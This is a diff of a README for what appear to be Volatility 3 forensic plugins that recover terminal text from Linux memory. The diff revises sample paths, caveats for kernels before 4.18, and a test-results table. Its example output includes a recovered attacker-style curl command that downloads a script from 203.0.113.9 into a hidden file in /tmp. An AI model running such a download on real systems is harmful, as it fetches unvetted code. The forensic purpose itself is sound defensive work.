@@ -41,12 +41,12 @@ To install the plugins permanently, copy both folders inside `plugins` into one 
 
 ## A worked example
 
-The sample is on the [releases page](https://github.com/Enoch208/vol3-terminals/releases), and the [demo](demo) can build one like it. It is the memory of a machine called `web1`. Several people are logged in to it, or left something running. All names, addresses and passwords are invented.
+The sample is the memory of a machine called `web1`. Several people are logged in to it, or left something running. All names, addresses and passwords are invented. Download `sample.zip` (93 MB, 826 MB unpacked) from the [releases page](https://github.com/Enoch208/vol3-terminals/releases), and unpack it in this folder. It holds the image, its symbol table and a record of what was really typed. The [demo](demo) can also build one like it.
 
 Start with the list. This is part of it, with some rows and columns left out:
 
 ```
-$ vol -p plugins -s symbols -f sample.elf linux.terminals.List
+$ vol -p plugins -s sample/symbols -f sample/sample.elf linux.terminals.List
 
 Terminal  Devpts  PID  Process  UID   Attached                Opened by
 pts/0     0:24    162  bash     1001  bash (162)              sshd (124), sshd (161)
@@ -71,7 +71,7 @@ User 1001 is running `ssh` in `pts/1`, so they have moved on to another machine.
 Some lines are left out here to keep it short.
 
 ```
-$ vol -p plugins -s symbols -f sample.elf linux.terminals.Text --pid 212
+$ vol -p plugins -s sample/symbols -f sample/sample.elf linux.terminals.Text --pid 212
 
 Terminal  PID  Process  UID   Source  Age     Text
 pts/1     181  bash     1001  typed   recent  sudo id
@@ -115,7 +115,7 @@ pts/4     262  sh       1002  screen  recent  all files are up to date
 This session had ended before the memory was saved, so it has no terminal, process or user any more. `--scan` finds what it left:
 
 ```
-$ vol -p plugins -s symbols -f sample.elf linux.terminals.Text --scan
+$ vol -p plugins -s sample/symbols -f sample/sample.elf linux.terminals.Text --scan
 
 unlinked/1  -  -  -  typed  leftover  tty
 unlinked/1  -  -  -  typed  leftover  curl -s -A 'Mozilla/5.0 (X11; Linux x86_64)' -o /tmp/.x http://203.0.113.9/tools/collect.sh
@@ -183,7 +183,8 @@ When a terminal closes, the kernel releases its two buffers without wiping them.
 Before version 4.18, Linux did not clear a terminal's buffer when the terminal was opened. Whatever that memory was used for before is still in the part that has not been written to. So on these kernels, text that would be `leftover` is called `uncertain`:
 
 - Only pieces with at least four readable characters in a row are shown, as the `strings` command does. `--raw` and `--dump` still give every byte.
-- A line can come from somewhere else in the kernel, even from another terminal. In the 4.15 test machine, one terminal's `uncertain` text named a different terminal.
+- A line can come from somewhere else on the machine, and may never have been typed or shown at all. In the 4.15 test machine, 15 of the `uncertain` lines in the typed text of open terminals were bytes that only happened to look like text.
+- `--scan` finds much more of this. There, 7 of the 9 buffers it listed held only old data, such as names of PAM modules. The other two were the two ends of a real closed session.
 - `recent` text is not affected.
 
 Kernels before 4.20 also do not wipe passwords typed at hidden prompts. New text usually overwrites them soon, but the end of one was still there in the 4.15 test machine.
@@ -242,23 +243,23 @@ python tests/damage.py sample/sample.elf sample/symbols damaged.elf
 
 ### Results
 
-The sample was built and checked with four kernels, from Ubuntu 18.04 to 25.10. The results were the same for all of them.
+The sample was built and checked with four kernels, from Ubuntu 18.04 to 25.10. The same lines were recovered from open terminals on all of them. Two things differed: 4.15 also showed [old data that nobody typed](#kernels-before-418), and on 6.17 nothing was left of the closed sessions.
 
-| Kernel | Ubuntu | Sessions correct, paused | Sessions correct, running | Typed lines recovered | By `linux.bash` | Hidden processes named |
-|---|---|---|---|---|---|---|
-| 4.15.0-20 | 18.04 | 16 of 16 | 16 of 16 | 44 of 46 | 27 of 46 | 3 of 3 |
-| 5.15.0-25 | 22.04 | 16 of 16 | 16 of 16 | 44 of 46 | 27 of 46 | 3 of 3 |
-| 6.8.0-31 | 24.04 | 16 of 16 | 16 of 16 | 44 of 46 | 27 of 46 | 3 of 3 |
-| 6.17.0-5 | 25.10 | 16 of 16 | 16 of 16 | 44 of 46 | 27 of 46 | 3 of 3 |
+| Kernel | Ubuntu | Sessions correct, paused | Sessions correct, running | Typed lines recovered | By `linux.bash` | Closed sessions recovered | Hidden processes named |
+|---|---|---|---|---|---|---|---|
+| 4.15.0-20 | 18.04 | 18 of 18 | 18 of 18 | 47 of 49 | 29 of 49 | 1 of 3 | 3 of 3 |
+| 5.15.0-25 | 22.04 | 18 of 18 | 18 of 18 | 47 of 49 | 29 of 49 | 1 of 3 | 3 of 3 |
+| 6.8.0-31 | 24.04 | 18 of 18 | 18 of 18 | 47 of 49 | 29 of 49 | 1 of 3 | 3 of 3 |
+| 6.17.0-5 | 25.10 | 18 of 18 | 18 of 18 | 47 of 49 | 29 of 49 | 0 of 3 | 3 of 3 |
 
-The two missing lines are passwords typed at hidden prompts on `web1` itself. The 46 leave out the session that was closed before the capture, the commands that only started another shell on `web1`, and the session that fills its buffer on purpose. Those are checked, but not counted. Two more lines were sent to a reverse shell before it had a terminal, and cannot be recovered.
+The two missing lines are passwords typed at hidden prompts on `web1` itself. The 49 leave out the sessions that were closed before the capture, the commands that only started another shell on `web1`, and the session that fills its buffer on purpose. Those are checked, but not counted. The terminal buffers of the closed sessions that were not recovered are no longer in the image. Such a session counts as correct if the plugins do not show its text as an open terminal's. Two more lines were sent to a reverse shell before it had a terminal, and cannot be recovered.
 
 These are test machines with known text, set up to cover many situations. How much is left on a real machine depends on how busy its terminals were.
 
 ## Limits
 
 - **Only terminals.** A command sent through a web shell, `ssh host command` or a plain reverse shell never passes through a terminal, so there is nothing to recover. Once a reverse shell has been given a terminal, what follows is recovered.
-- **Closed sessions fade.** Once a session ends, its text lasts only until the memory is used again. In the test images, one closed session of three was still there.
+- **Closed sessions fade.** Once a session ends, its text lasts only until the memory is used again. In three of the four test images, one closed session of three was still there. In the fourth, none was.
 - **`--scan` can miss a terminal** if its interrupt, quit or suspend key was changed or turned off, as GNU `screen` does while it is attached.
 - **4,096 bytes each way.** On a busy terminal, that can be less than one screen of output. Typed text usually reaches much further back.
 - **Some typed lines are lost or [joined](#leftover-text).** After a reset, new text overwrites the old from the beginning.
